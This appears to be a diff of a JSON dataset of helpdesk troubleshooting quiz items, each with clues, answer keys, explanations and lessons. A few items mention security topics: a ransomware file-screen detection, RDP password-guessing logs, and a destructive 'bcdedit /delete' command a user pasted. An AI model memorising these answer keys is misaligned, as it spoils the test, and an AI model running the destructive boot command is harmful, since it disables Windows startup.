-    "logs": "FSRM file screen 'Known ransom extensions': attempts to save *.docx.vx3, *.pdf.vx3 and HOW_DECRYPT.txt by CORP\\dpatel from LT-0733. Response script ran: deny share access for that user.",
-    "remote": "LT-0733: Documents folder already full of *.vx3 files and HOW_DECRYPT.txt. Process 'winupdhlp.exe' from %APPDATA% started 10:22.",
-    "change": "\"I opened a link in a CV someone emailed for the vacancy.\"",
-    "svc": "files02\\hr: about 40 files renamed before the block; snapshots from 09:00 available.",
-    "ad": "dpatel account normal, not locked."
+    "logs": "C:\\Jobs\\payexport.log:\n02:00:04 Writing \\\\files01\\payroll\\out\\bank_upload.xlsx\n02:00:04 ERROR System.IO.IOException: The process cannot access the file '\\\\files01\\payroll\\out\\bank_upload.xlsx' because it is being used by another process.",
+    "svc": "FILES01 Open Files: \\payroll\\out\\bank_upload.xlsx, Accessed By d.keller, Open Mode Write+Read, open since 17:48 yesterday.",
+    "others": "\"Dagmar checked last month's upload file before she left yesterday. Her PC is still on.\"",
+    "ad": "svc_payexport: Modify on \\payroll\\out, unchanged."
    },
    "key": [
     "logs",
-    "remote"
+    "svc"
    ],
-   "why": "Ransomware on LT-0733 encrypted the user's local files and started on the HR share; the FSRM file screen caught the known extension pattern and the response script cut the user off after about 40 files. Isolate the laptop, restore those 40 files from the 09:00 snapshot, and rebuild the laptop.",
-   "lesson": "File screens and canary files on servers can stop ransomware spreading. A burst of blocked writes with odd extensions from one user = isolate that user's machine immediately.",
+   "why": "Dagmar opened the job's fixed-name output file in Excel and left it open overnight. When the job tried to overwrite it, the file was locked. Close her session's handle (after checking she has nothing unsaved), rerun the job, and change the job to write date-stamped files that people open as copies.",
+   "lesson": "Scheduled jobs and people shouldn't share one fixed file. Write a new file each run, and when a job reports 'used by another process', check Open Files on the server.",
    "topics": [
-    "Security",
-    "File servers",
-    "Incident response"
+    "Windows Server",
+    "Automation"
    ],
    "near": {
-    "share_perms": "The access removal was the automatic response, not the problem. Why was the user writing renamed files?"
-   },
-   "from": "Storage alert (FSRM)"
+    "group_missing": "The service account's rights haven't changed, and the error names a process holding the file, not missing permissions."
+   }
   },
   {
    "id": "hd-0284",
@@ -13789,32 +13780,31 @@
    "from": "Messaging admin"
   },
   {
-   "id": "hd-0286",
-   "dx": "outlook_addin",
-   "subj": "Outlook keeps saying it had a serious problem and closing",
-   "body": "Since Monday most of the finance team's Outlook shows a message about a 'serious problem' and closes, sometimes several times a day. When it reopens it's fine for a while. Other departments seem OK.",
+   "id": "hd-0169",
+   "dx": "display_cable",
+   "from": "Facilities, Boardroom bookings",
+   "subj": "Boardroom TV keeps blacking out during presentations",
+   "body": "When people plug into the boardroom table connector, the big TV shows their laptop, then goes black for a few seconds every minute or so, sometimes with little white sparkles. Very embarrassing in front of the board.",
    "c": {
-    "error": "\"Outlook experienced a serious problem with the 'ExampleInvoice Capture' add-in. If you have seen this message multiple times, you should disable this add-in and check to see if an update is available.\"",
-    "logs": "Application Error 1000: Faulting application name: OUTLOOK.EXE, Faulting module name: InvCapture64.dll, Exception code: 0xc0000005.",
-    "chg": "CHG-4420 (Mon): Invoice capture add-in v5 deployed to Finance.",
-    "remote": "With the add-in disabled for one user for two days: no crashes.",
-    "res": "OST sizes normal. Office build current."
+    "others": "\"Every laptop does it, Macs and Windows ones.\"",
+    "remote": "Laptop display settings: 3840x2160 at 60 Hz to the TV. Changed to 1920x1080 at 60 Hz: picture rock solid for 30 minutes.",
+    "chg": "AV project closed 3 weeks ago: 'Replace 1080p projector with 85-inch 4K TV. Re-use the existing 15 m HDMI run under the floor (labelled High Speed, installed 2014).'",
+    "svc": "The TV's built-in media player plays a 4K test video from USB perfectly."
    },
    "key": [
-    "error",
-    "logs",
-    "remote"
+    "remote",
+    "chg"
    ],
-   "why": "The invoice capture add-in deployed on Monday crashes inside Outlook. Outlook names it in the warning and the crash event names its DLL, and disabling it stops the crashes. Roll it back for Finance until the vendor fixes it.",
-   "lesson": "When Outlook names an add-in in its crash warning, believe it. Check what was deployed to that department just before it started.",
+   "why": "4K at 60 Hz needs about 18 Gbit/s, but the old under-floor lead was only certified for 10.2 Gbit/s, and over 15 m it can't carry the signal cleanly. Bit errors show up as sparkles and the TV drops the link. At 1080p it copes. Replace it with a Premium/Ultra High Speed certified lead (or an active/fibre HDMI cable for that length).",
+   "lesson": "Sparkles and periodic blackouts that disappear at a lower resolution mean the cable can't carry the bandwidth. Check the cable's certification whenever the display is upgraded.",
    "topics": [
-    "Outlook",
-    "Microsoft 365"
+    "Hardware",
+    "AV",
+    "Displays"
    ],
    "near": {
-    "ost_corrupt": "A cache problem wouldn't hit a whole team at once after a deployment. What does the warning name?"
-   },
-   "from": "Finance team (via team lead)"
+    "gpu_failing": "Every laptop does it, Mac and Windows alike. Look at what they all share on the way to the TV."
+   }
   },
   {
    "id": "ap-0165",
@@ -14012,31 +14002,35 @@
    "set": "aplus"
   },
   {
-   "id": "hd-0290",
-   "dx": "queue_paused",
-   "from": "Olga, Finance",
-   "subj": "Finance printer takes our jobs but nothing comes out",
-   "body": "None of us in finance can print to FIN-MFP1 since about 11. Jobs say 'Sent to printer' and then nothing. The printer's screen says Ready. Other printers work fine for us.",
+   "id": "ap-0150",
+   "dx": "bootloader",
+   "from": "Shirin, Developer (personal PC)",
+   "subj": "Followed a 'faster startup' video, now stuck",
+   "body": "I watched a video about making Windows start faster and typed in a few commands it showed. Now the PC goes to a recovery screen every time instead of Windows.",
    "c": {
-    "svc": "PRINT01: Print Spooler running.\nGet-Printer -ComputerName PRINT01 -Name FIN-MFP1 | Format-List Name,PrinterStatus,JobCount\nName          : FIN-MFP1\nPrinterStatus : Paused\nJobCount      : 23",
-    "chg": "IT job log 10:50, S. Novak: 'Paused FIN-MFP1 queue on PRINT01 while the engineer replaced the drum.' No closing note.",
-    "ping": "FIN-MFP1 (10.60.1.40) replies; its web page shows Ready, no errors.",
-    "others": "\"Everyone in Finance. People printing to HR-MFP2 on the same server are fine.\""
+    "devmgr": "Not possible: the PC never gets as far as Windows.",
+    "eventvwr": "Not possible: the PC never gets as far as Windows.",
+    "taskmgr": "Not possible: the PC never gets as far as Windows.",
+    "msinfo": "Not possible: the PC never gets as far as Windows.",
+    "ipconfig": "Not possible: the PC never gets as far as Windows.",
+    "av": "Not possible: the PC never gets as far as Windows.",
+    "change": "\"One of the commands was bcdedit /delete with a long code in curly brackets. I copied it from the video.\"",
+    "post": "POST completes, then a blue Windows recovery screen instead of the sign-in screen, every time.",
+    "safemode": "WinRE Command Prompt: bcdedit /enum lists 'Windows Boot Manager' but no 'Windows Boot Loader' entry. C:\\Windows is intact.",
+    "bios": "SSD detected, SMART OK. Boot order: Windows Boot Manager first."
    },
    "key": [
-    "svc",
-    "chg"
+    "change",
+    "safemode"
    ],
-   "why": "A technician paused the server queue during maintenance and forgot to resume it. The spooler and the printer are fine; the queue simply holds every job. Resume the queue and the 23 jobs will print.",
-   "lesson": "Jobs pile up in one queue while the device is Ready and other queues on the same server print: check that queue's own state (Paused, Use Printer Offline) before restarting the spooler.",
+   "why": "The pasted bcdedit command deleted the boot entry for Windows. Windows itself is intact, but the boot manager has no entry to start.",
+   "lesson": "bcdedit edits the boot menu itself: export a backup first (bcdedit /export) and never paste commands you don't understand. bcdboot C:\\Windows recreates the entry.",
    "topics": [
-    "Printing",
-    "Windows Server"
+    "Operating Systems",
+    "Boot process",
+    "Command line"
    ],
-   "near": {
-    "spooler": "The spooler on PRINT01 is running and other queues on it print normally. Only one queue is holding its jobs.",
-    "printer_firmware": "The printer answers and reports Ready. It isn't getting anything because the server is holding the jobs."
-   }
+   "set": "aplus"
   },
   {
    "id": "hd-0291",
@@ -14285,29 +14279,32 @@
    }
   },
   {
-   "id": "ap-0170",
-   "dx": "display_cable",
-   "from": "Sasha, Remote worker",
-   "subj": "Home office screen flickers when I move my laptop",
-   "body": "At home my laptop connects to a big monitor with one cable from the side of the laptop. If I nudge the laptop the monitor flickers or goes dark. In the office it's fine.",
+   "id": "hd-0270",
+   "dx": "ssh_hostkey",
+   "subj": "Bank SFTP transfer failing since the weekend",
+   "body": "Our scheduled WinSCP upload of the payment file to the bank fails since Saturday. The bank says they moved to new servers at the weekend and sent a notice we probably ignored.",
    "c": {
-    "visual": "User's own USB-C to DisplayPort cable: the USB-C plug end is bent and the overmould is cracked where the cable leaves the plug.",
-    "change": "\"It fell behind the desk a while ago and got caught in the drawer.\"",
-    "swap": "Office's USB-C to DisplayPort cable on the same laptop port and monitor: no flicker, even moving the laptop around. Sasha's cable on another laptop: flickers.",
-    "devmgr": "Display adapter working properly."
+    "error": "WinSCP log: \"Host key does not match the configured key 'ssh-ed25519 255 SHA256:Xq3...'!\" Connection closed.",
+    "remote": "Bank notice email (Thursday): 'SFTP platform migration on Saturday. New server fingerprint: ssh-ed25519 255 SHA256:Lk9...'. The fingerprint offered now matches the notice.",
+    "ad": "Service account for the job enabled; bank credentials not changed.",
+    "ping": "sftp.bank.example resolves to a new address; TCP 22 connects (Test-NetConnection: True).",
+    "logs": "Job history: last success Friday."
    },
    "key": [
-    "visual",
-    "swap"
+    "error",
+    "remote"
    ],
-   "why": "The cable is damaged at the plug, so moving it breaks the connection. The fault follows the cable to another laptop, so the laptop's port is fine.",
-   "lesson": "Test both ends: if the fault follows the cable to another device it's the cable; if it stays with the port, it's the port.",
+   "why": "The bank's new SFTP servers present a new identity, and the script pins the old one with -hostkey, so WinSCP refuses to connect. The new fingerprint matches what the bank announced in advance. Update the pinned value in the script.",
+   "lesson": "Scripts that pin a server's SSH fingerprint break, safely, when the server moves. Update the pin only after checking the new value against a source you trust, like the provider's own notice.",
    "topics": [
-    "Hardware",
-    "Laptops",
-    "Displays"
+    "SSH",
+    "SFTP",
+    "Automation"
    ],
-   "set": "aplus"
+   "near": {
+    "firewall_rule": "TCP 22 connects fine. The client rejects the server's identity after connecting."
+   },
+   "from": "Mark, Integration Team"
   },
   {
    "id": "hd-0295",
@@ -14889,31 +14886,31 @@
    }
   },
   {
-   "id": "hd-0307",
-   "dx": "share_perms",
-   "from": "Paul, Engineering",
-   "subj": "Drawings folder works some days and not others",
-   "body": "Some mornings I can open \\\\corp.example\\eng\\drawings fine, other days it tells me I don't have permission. Same for Jo. Rebooting sometimes fixes it, sometimes breaks it.",
+   "id": "hd-0275",
+   "dx": "faulty_ram",
+   "subj": "One new PC fails imaging at a different step every time",
+   "body": "Out of a batch of 40 identical desktops, one keeps failing the build. Each attempt dies somewhere different: sometimes applying the image, sometimes installing Office. The other 39 went through first time.",
    "c": {
-    "svc": "DFS folder \\\\corp.example\\eng\\drawings has two targets: \\\\FILES04\\drawings and \\\\FILES07\\drawings (added last week).\nFILES04 Get-SmbShareAccess: Everyone Allow Full\nFILES07 Get-SmbShareAccess: BUILTIN\\Administrators Allow Full\nNTFS on both: identical (replicated), CORP\\Eng-Staff Modify.",
-    "remote": "Folder Properties > DFS tab while failing: active target \\\\FILES07\\drawings. On a day it works: \\\\FILES04\\drawings.",
-    "ad": "Paul and Jo: members of CORP\\Eng-Staff, unchanged for a year.",
-    "chg": "CHG-3160: FILES07 added as a second DFS target for drawings, with DFS Replication."
+    "logs": "Task sequence failures on this PC: 'Failed to apply image: 0x80070570' (attempt 1), 'Office setup: hash mismatch on downloaded file' (attempt 2), 'Unexpected restart during driver install' (attempt 3).",
+    "remote": "MemTest86 from USB: pass 1 'Test 6 [Moving inversions, 64 bit pattern]' errors at addresses all within one DIMM. Swapping that DIMM with a module from a spare unit: build completes first time.",
+    "res": "SSD SMART clean. Disk self-test passed.",
+    "ping": "Same switch and deployment server as the other 39, all fine.",
+    "chg": "Same image, same task sequence for all 40."
    },
    "key": [
-    "svc",
-    "remote"
+    "remote",
+    "logs"
    ],
-   "why": "The new DFS target's share was created granting only Administrators, while the old target allows Everyone at share level. Clients get referred to either server, so access depends on which one they picked at logon. Fix the share permissions on FILES07 to match.",
-   "lesson": "Intermittent 'access denied' through a DFS namespace: check which target the client is using (DFS tab) and compare share and NTFS permissions on every target. They must match.",
+   "why": "A defective memory module corrupts data in flight, so file checks fail at random points (0x80070570 is 'file or directory is corrupted'). The rest of the batch and the network are fine, and swapping the DIMM fixes it. Return the module under warranty.",
+   "lesson": "Random, non-repeating failures on one machine of an identical batch point at that machine's hardware. Memory is the usual suspect when data checks (hashes, CRC) fail.",
    "topics": [
-    "File services",
-    "DFS"
+    "Hardware",
+    "Deployment"
    ],
    "near": {
-    "group_missing": "They're in Eng-Staff and NTFS grants it Modify on both servers. One server's share layer is different.",
-    "file_locked": "It isn't one file: the whole folder is refused, and only through one server."
-   }
+    "failed_disk": "The disk tests clean. The corruption happens before data ever reaches it."
+   },
+   "from": "Deployment engineer"
   },
   {
    "id": "ap-0177",
@@ -15117,26 +15114,26 @@
    }
   },
   {
-   "id": "ap-0180",
-   "dx": "monitor_input",
-   "from": "Theo, Finance analyst",
-   "subj": "My desktop picture keeps vanishing every so often",
-   "body": "I use the big monitor with my desktop. Every so often the picture vanishes, a 'USB-C' label pops up for a second, then it's black. Pressing a monitor button brings my desktop back. My personal laptop also sits on the desk connected to the monitor to charge.",
+   "id": "ap-0187",
+   "dx": "airplane_mode",
+   "from": "Elena, Regional sales",
+   "subj": "Laptop can't find my phone's hotspot on the road",
+   "body": "I'm working from a client's car park and my laptop can't see my phone's hotspot at all. It worked yesterday at the hotel. I've restarted the laptop twice and turned its Wi-Fi off and on.",
    "c": {
-    "visual": "Monitor menu: 'Auto input select: On'. The desktop uses DisplayPort; the laptop is connected to the monitor's USB-C socket for charging, lid closed.",
-    "change": "\"I started charging my laptop from the monitor's USB-C last week to save a socket.\"",
-    "eventvwr": "Desktop: no errors when the picture goes; a remote session shows Windows carrying on normally.",
-    "swap": "Laptop left unplugged for a day: no black-outs."
+    "ipconfig": "Laptop: netsh wlan show networks lists four nearby networks (the client's office and a café). The phone's hotspot is not among them.",
+    "visual": "Phone status bar: plane icon. In the phone's settings the hotspot toggle is greyed out.",
+    "symptom": "\"I turned something on overnight at the hotel so the phone wouldn't buzz.\"",
+    "devmgr": "Laptop Wi-Fi adapter working properly."
    },
    "key": [
     "visual",
-    "change"
+    "symptom"
    ],
-   "why": "The closed laptop wakes briefly in the background and sends video over USB-C. With auto input select on, the monitor jumps to the USB-C source and the desktop's picture disappears.",
-   "lesson": "Auto input select is handy on hot desks, but with two sources connected it can jump to the wrong one. Set the input manually, or stop the second source sending video.",
+   "why": "The phone is still in airplane mode from the night before, so it has no mobile data and can't run a hotspot. The laptop sees other networks, so its Wi-Fi is fine.",
+   "lesson": "Check both ends. A hotspot needs the phone's cellular data and Wi-Fi radio on. If the laptop sees other networks, the fault is on the phone side; for quiet nights, use Do Not Disturb instead.",
    "topics": [
-    "Hardware",
-    "Display"
+    "Mobile Devices",
+    "Networking"
    ],
    "set": "aplus"
   },
@@ -15166,25 +15163,27 @@
    }
   },
   {
-   "id": "ap-0181",
-   "dx": "pickup_roller",
-   "from": "Warehouse dispatch desk",
-   "subj": "Packing slips get stuck half pulled in at an angle",
-   "body": "Our dispatch printer keeps stopping with a sheet sticking out of the tray area at an angle, half pulled in and crinkled at the front. It's worse in the afternoon rush when it prints non-stop. The warehouse is pretty damp in winter.",
+   "id": "ap-0123",
+   "dx": "display_cable",
+   "from": "Diane, Reception (older PC)",
+   "subj": "Everything on screen looks pink",
+   "body": "My screen went all pink and purple this morning. White looks pink. The cleaners were in last night.",
    "c": {
-    "swap": "Paper from a sealed ream kept in the dry office for a week: same problem.",
-    "visual": "Tray 1 pickup roller: rubber cracked across its width with a flat, hardened spot. The separation pad is fine.",
-    "symptom": "\"It only ever takes one sheet at a time, never two stuck together.\"",
-    "change": "\"It's printed about 300,000 pages. Nothing inside has ever been replaced.\""
+    "visual": "Older monitor on a VGA (D-sub) cable. At the PC end, the connector is only half screwed in and pin 2 (green) is bent flat.",
+    "bios": "BIOS setup screen is pink too.",
+    "swap": "Different VGA cable: colours normal.",
+    "devmgr": "Display adapter working properly. No colour profile changes."
    },
    "key": [
     "visual",
     "swap"
    ],
-   "why": "The pickup roller is cracked and flat-spotted, so it grips unevenly and pulls sheets in crooked and only partway. Dry paper didn't help, so damp stock isn't the cause.",
-   "lesson": "Rule out the paper first (dry, fresh, correct weight). If the problem stays, inspect the pickup roller: cracked or flat-spotted rubber grips unevenly and leaves sheets crooked or half-fed.",
+   "why": "The bent pin breaks the green channel of the analogue signal, so red and blue alone make whites look pink. It's pink in BIOS too, so Windows isn't involved.",
+   "lesson": "A colour cast on an analogue VGA connection = a missing colour channel: check for bent pins and loose connectors. If it shows in BIOS too, it's not the OS.",
    "topics": [
-    "Printers"
+    "Hardware",
+    "Displays",
+    "Connectors"
    ],
    "set": "aplus"
   },
@@ -15243,27 +15242,73 @@
    }
   },
   {
-   "id": "ap-0182",
-   "dx": "failed_disk",
-   "from": "Ahmed, Planning office",
-   "subj": "Blue screen KERNEL_DATA_INPAGE_ERROR a few times a week",
-   "body": "My desktop blue-screens with KERNEL_DATA_INPAGE_ERROR a few times a week, usually when I open big drawings. IT already swapped the RAM last month and it still happens.",
+   "id": "ap-0199",
+   "dx": "rdp_exposed",
+   "from": "Owner, Brightline Joinery",
+   "subj": "Office PC fan roaring all day and the router lights never stop",
+   "body": "The PC in the office that I use from home has its fan going flat out all the time, even when nobody is in. The router lights flicker non-stop. Is it a virus?",
    "c": {
-    "eventvwr": "System: BugCheck 0x0000007a (KERNEL_DATA_INPAGE_ERROR), parameter 2 = 0xc000009c (STATUS_DEVICE_DATA_ERROR). Also disk Event 7: 'The device, \\Device\\Harddisk0\\DR0, has a bad block.'",
-    "swap": "Memory test, 4 passes on the new RAM: no errors.",
-    "bios": "SMART status: Caution. Reallocated sectors 640, pending sectors 96.",
-    "change": "\"Nothing new. The PC is about six years old.\""
+    "eventvwr": {
+     "table": {
+      "columns": [
+       "Time",
+       "Event ID",
+       "Account",
+       "Source Network Address"
+      ],
+      "rows": [
+       [
+        "02:14:07",
+        "4625",
+        "ADMINISTRATOR",
+        "203.0.113.45"
+       ],
+       [
+        "02:14:07",
+        "4625",
+        "ADMIN",
+        "203.0.113.45"
+       ],
+       [
+        "02:14:08",
+        "4625",
+        "SCANNER",
+        "198.51.100.23"
+       ],
+       [
+        "02:14:08",
+        "4625",
+        "RECEPTION",
+        "203.0.113.45"
+       ],
+       [
+        "02:14:09",
+        "4625",
+        "USER1",
+        "198.51.100.23"
+       ]
+      ]
+     },
+     "note": "Security log: about 40,000 'An account failed to log on' events in the last 24 hours, all from outside addresses."
+    },
+    "visual": "Router admin page, Port Forwarding: external TCP 3389 → 192.168.1.20:3389 (this PC). Added two years ago.",
+    "taskmgr": "lsass.exe and svchost.exe (TermService) busy; CPU 60%.",
+    "av": "Full scan complete: no threats found.",
+    "symptom": "\"I connect to it from my house with the Microsoft remote thing so I can do the invoices.\""
    },
    "key": [
     "eventvwr",
-    "bios"
+    "visual"
    ],
-   "why": "Windows couldn't read paged data back from the drive because of bad sectors (status 0xC000009C), so it stopped with KERNEL_DATA_INPAGE_ERROR. The RAM tests clean; the drive is the cause.",
-   "lesson": "Stop 0x7A with 0xC000009C or 0xC000016A means Windows couldn't read paged data from disk. Check the drive (SMART, bad-block events) before replacing more RAM.",
+   "why": "The PC's remote-access service is published straight to the internet through a router port forward. Automated scanners are trying passwords around the clock, which loads the PC and the link. Nothing is installed on it yet, but one weak password away from a breach.",
+   "lesson": "Never forward TCP 3389 to the internet. Use a VPN or a remote-access gateway, enable NLA and account lockout, and check Security event 4625 for password-guessing from outside addresses.",
    "topics": [
-    "Hardware",
-    "Storage"
+    "Security",
+    "Networking"
    ],
+   "near": {
+    "rat": "The scan is clean and nothing unknown is installed. Who is knocking, and how are they reaching this PC from outside?"
+   },
    "set": "aplus"
   },
   {
@@ -15678,26 +15723,26 @@
    }
   },
   {
-   "id": "ap-0187",
-   "dx": "airplane_mode",
-   "from": "Elena, Regional sales",
-   "subj": "Laptop can't find my phone's hotspot on the road",
-   "body": "I'm working from a client's car park and my laptop can't see my phone's hotspot at all. It worked yesterday at the hotel. I've restarted the laptop twice and turned its Wi-Fi off and on.",
+   "id": "ap-0180",
+   "dx": "monitor_input",
+   "from": "Theo, Finance analyst",
+   "subj": "My desktop picture keeps vanishing every so often",
+   "body": "I use the big monitor with my desktop. Every so often the picture vanishes, a 'USB-C' label pops up for a second, then it's black. Pressing a monitor button brings my desktop back. My personal laptop also sits on the desk connected to the monitor to charge.",
    "c": {
-    "ipconfig": "Laptop: netsh wlan show networks lists four nearby networks (the client's office and a café). The phone's hotspot is not among them.",
-    "visual": "Phone status bar: plane icon. In the phone's settings the hotspot toggle is greyed out.",
-    "symptom": "\"I turned something on overnight at the hotel so the phone wouldn't buzz.\"",
-    "devmgr": "Laptop Wi-Fi adapter working properly."
+    "visual": "Monitor menu: 'Auto input select: On'. The desktop uses DisplayPort; the laptop is connected to the monitor's USB-C socket for charging, lid closed.",
+    "change": "\"I started charging my laptop from the monitor's USB-C last week to save a socket.\"",
+    "eventvwr": "Desktop: no errors when the picture goes; a remote session shows Windows carrying on normally.",
+    "swap": "Laptop left unplugged for a day: no black-outs."
    },
    "key": [
     "visual",
-    "symptom"
+    "change"
    ],
-   "why": "The phone is still in airplane mode from the night before, so it has no mobile data and can't run a hotspot. The laptop sees other networks, so its Wi-Fi is fine.",
-   "lesson": "Check both ends. A hotspot needs the phone's cellular data and Wi-Fi radio on. If the laptop sees other networks, the fault is on the phone side; for quiet nights, use Do Not Disturb instead.",
+   "why": "The closed laptop wakes briefly in the background and sends video over USB-C. With auto input select on, the monitor jumps to the USB-C source and the desktop's picture disappears.",
+   "lesson": "Auto input select is handy on hot desks, but with two sources connected it can jump to the wrong one. Set the input manually, or stop the second source sending video.",
    "topics": [
-    "Mobile Devices",
-    "Networking"
+    "Hardware",
+    "Display"
    ],
    "set": "aplus"
   },
@@ -16531,30 +16576,31 @@
    "set": "aplus"
   },
   {
-   "id": "hd-0342",
-   "dx": "queue_paused",
-   "from": "Peter, Sales",
-   "subj": "Office printer stuck 'offline' on my laptop only",
-   "body": "Since I worked from home last week, the office printer shows 'Offline' on my laptop and my jobs just sit there. Everybody else prints to it. I'm back at my desk, plugged in.",
+   "id": "hd-0266",
+   "dx": "startup_apps",
+   "subj": "Old reception PC sounds like it's grinding after switching on",
+   "body": "Our reception PC is an older one with a normal hard drive. In the morning it makes a lot of noise and the light stays on for ages, can't open the booking system for ten minutes. Is the drive dying?",
    "c": {
-    "remote": "Printers & scanners > SALES-MFP > Open print queue: title 'SALES-MFP - Use Printer Offline'. Printer menu: 'Use Printer Offline' ticked. 3 documents waiting.",
-    "ping": "SALES-MFP (10.60.3.12) replies from Peter's laptop.",
-    "ipcfg": "10.30.3.71/24 from the office DHCP scope.",
-    "change": "\"At home it kept popping up that the office printer couldn't be found, so I clicked something in the printer window to make it stop.\""
+    "res": "First 10 min after sign-in: disk 100% active, queue length 8. Top disk users: OneDrive, an old 'PhotoSync' client, Adobe updater, two printer apps, a music player, the booking app's own updater. After 12 min: disk 3%.",
+    "logs": "SMART (CrystalDiskInfo): Health Good. Reallocated sectors 0, pending 0. No disk errors in System log.",
+    "remote": "Task Manager > Startup apps: 14 enabled, 7 with 'High' impact. Reception only uses the browser-based booking system and email.",
+    "change": "\"Different temps have installed things on it over the years.\""
    },
    "key": [
-    "remote",
-    "change"
+    "res",
+    "remote"
    ],
-   "why": "At home Peter ticked 'Use Printer Offline', which makes Windows hold every job for that printer locally, like a pause. It stays set when he's back in the office. Untick it and the waiting jobs print.",
-   "lesson": "'Offline' on one laptop while the printer works for others: open the queue and check the Printer menu for 'Use Printer Offline' or 'Pause Printing' before reinstalling anything.",
+   "why": "Fourteen startup programs all read from a slow mechanical disk at once. The drive is healthy; it's just saturated until they finish loading. Remove what reception doesn't need (and plan an SSD).",
+   "lesson": "A spinning disk at 100% only after start-up, with clean SMART, is load, not failure. Check SMART before replacing a 'noisy' drive.",
    "topics": [
-    "Printing",
-    "Windows"
+    "Windows",
+    "Performance",
+    "Hardware"
    ],
    "near": {
-    "printer_ip": "The printer answers on its usual address from his laptop. His own queue is holding the jobs."
-   }
+    "failed_disk": "SMART is clean and the disk goes quiet once programs finish loading. What is it reading?"
+   },
+   "from": "Reception (shared PC)"
   },
   {
    "id": "hd-0343",
@@ -16665,73 +16711,27 @@
    }
   },
   {
-   "id": "ap-0199",
-   "dx": "rdp_exposed",
-   "from": "Owner, Brightline Joinery",
-   "subj": "Office PC fan roaring all day and the router lights never stop",
-   "body": "The PC in the office that I use from home has its fan going flat out all the time, even when nobody is in. The router lights flicker non-stop. Is it a virus?",
+   "id": "ap-0182",
+   "dx": "failed_disk",
+   "from": "Ahmed, Planning office",
+   "subj": "Blue screen KERNEL_DATA_INPAGE_ERROR a few times a week",
+   "body": "My desktop blue-screens with KERNEL_DATA_INPAGE_ERROR a few times a week, usually when I open big drawings. IT already swapped the RAM last month and it still happens.",
    "c": {
-    "eventvwr": {
-     "table": {
-      "columns": [
-       "Time",
-       "Event ID",
-       "Account",
-       "Source Network Address"
-      ],
-      "rows": [
-       [
-        "02:14:07",
-        "4625",
-        "ADMINISTRATOR",
-        "203.0.113.45"
-       ],
-       [
-        "02:14:07",
-        "4625",
-        "ADMIN",
-        "203.0.113.45"
-       ],
-       [
-        "02:14:08",
-        "4625",
-        "SCANNER",
-        "198.51.100.23"
-       ],
-       [
-        "02:14:08",
-        "4625",
-        "RECEPTION",
-        "203.0.113.45"
-       ],
-       [
-        "02:14:09",
-        "4625",
-        "USER1",
-        "198.51.100.23"
-       ]
-      ]
-     },
-     "note": "Security log: about 40,000 'An account failed to log on' events in the last 24 hours, all from outside addresses."
-    },
-    "visual": "Router admin page, Port Forwarding: external TCP 3389 → 192.168.1.20:3389 (this PC). Added two years ago.",
-    "taskmgr": "lsass.exe and svchost.exe (TermService) busy; CPU 60%.",
-    "av": "Full scan complete: no threats found.",
-    "symptom": "\"I connect to it from my house with the Microsoft remote thing so I can do the invoices.\""
+    "eventvwr": "System: BugCheck 0x0000007a (KERNEL_DATA_INPAGE_ERROR), parameter 2 = 0xc000009c (STATUS_DEVICE_DATA_ERROR). Also disk Event 7: 'The device, \\Device\\Harddisk0\\DR0, has a bad block.'",
+    "swap": "Memory test, 4 passes on the new RAM: no errors.",
+    "bios": "SMART status: Caution. Reallocated sectors 640, pending sectors 96.",
+    "change": "\"Nothing new. The PC is about six years old.\""
    },
    "key": [
     "eventvwr",
-    "visual"
+    "bios"
    ],
-   "why": "The PC's remote-access service is published straight to the internet through a router port forward. Automated scanners are trying passwords around the clock, which loads the PC and the link. Nothing is installed on it yet, but one weak password away from a breach.",
-   "lesson": "Never forward TCP 3389 to the internet. Use a VPN or a remote-access gateway, enable NLA and account lockout, and check Security event 4625 for password-guessing from outside addresses.",
+   "why": "Windows couldn't read paged data back from the drive because of bad sectors (status 0xC000009C), so it stopped with KERNEL_DATA_INPAGE_ERROR. The RAM tests clean; the drive is the cause.",
+   "lesson": "Stop 0x7A with 0xC000009C or 0xC000016A means Windows couldn't read paged data from disk. Check the drive (SMART, bad-block events) before replacing more RAM.",
    "topics": [
-    "Security",
-    "Networking"
+    "Hardware",
+    "Storage"
    ],
-   "near": {
-    "rat": "The scan is clean and nothing unknown is installed. Who is knocking, and how are they reaching this PC from outside?"
-   },
    "set": "aplus"
   },
   {
@@ -17951,6 +17951,280 @@
    ],
    "near": {
     "battery_worn": "The battery isn't the problem: every error is about saving, and Settings shows the storage at 127.6 of 128 GB."
+   }
+  },
+  {
+   "id": "hd-0374",
+   "dx": "apa_gpu_power",
+   "set": "aplus",
+   "from": "Home user, PC builder",
+   "subj": "Fans spin on my upgraded gaming PC but the monitor stays black",
+   "body": "I moved my PC into a nicer case at the weekend and put everything back the way it was. Now it lights up and all the fans on the case spin, but there's no picture at all. The monitor is fine with my laptop.",
+   "c": {
+    "change": "\"Only the case. Same parts, same cables. I had one cable left over but I think that was a spare.\"",
+    "post": "One long and two short beeps, then nothing on screen. The VGA light on the motherboard stays on.",
+    "visual": "RAM and CPU cooler seated. The card sits fully in the slot and its latch is closed. The 8-pin socket on top of the card is empty.",
+    "multimeter": "PSU tester: +3.3 V, +5 V, +12 V all within tolerance.",
+    "swap": "With the card removed and the monitor on the motherboard's HDMI port, it boots to Windows normally."
+   },
+   "key": [
+    "visual",
+    "swap"
+   ],
+   "why": "The video card needs more power than the slot provides and has its own 8-pin socket, which was left empty after the case swap: the 'spare' cable was the PCIe power lead. The board reports a video failure, and the PC boots fine without the card.",
+   "lesson": "After any rebuild, a leftover cable is a clue. High-end graphics cards need their own PCIe power lead as well as the slot.",
+   "topics": [
+    "PC hardware",
+    "Troubleshooting POST"
+   ],
+   "near": {
+    "gpu_failing": "The card has not been proven bad yet. Does it have everything it needs to start?"
+   }
+  },
+  {
+   "id": "hd-0375",
+   "dx": "hdc_cert_chain",
+   "from": "Web team",
+   "subj": "New customer portal: fine in our browsers, partners get security errors",
+   "body": "We put the portal live yesterday with a fresh certificate. Chrome and Edge on our PCs show the padlock. A partner's system and our own monitoring script both refuse to connect.",
+   "c": {
+    "error": "curl: (60) SSL certificate problem: unable to get local issuer certificate",
+    "change": "\"New certificate from the same public CA as always. I copied the .crt and the .key to the new server.\"",
+    "remote": "openssl s_client -connect portal.example.com:443 -servername portal.example.com\nCertificate chain\n 0 s:CN=portal.example.com\n   i:C=US, O=Example Trust, CN=Example Trust TLS CA 2\nVerify return code: 21 (unable to verify the first certificate)",
+    "clock": "Server, partner and monitoring hosts are all within one second of NTP. Certificate is valid from yesterday for 90 days.",
+    "dns": "portal.example.com resolves to the new server from inside and outside."
+   },
+   "key": [
+    "remote",
+    "error"
+   ],
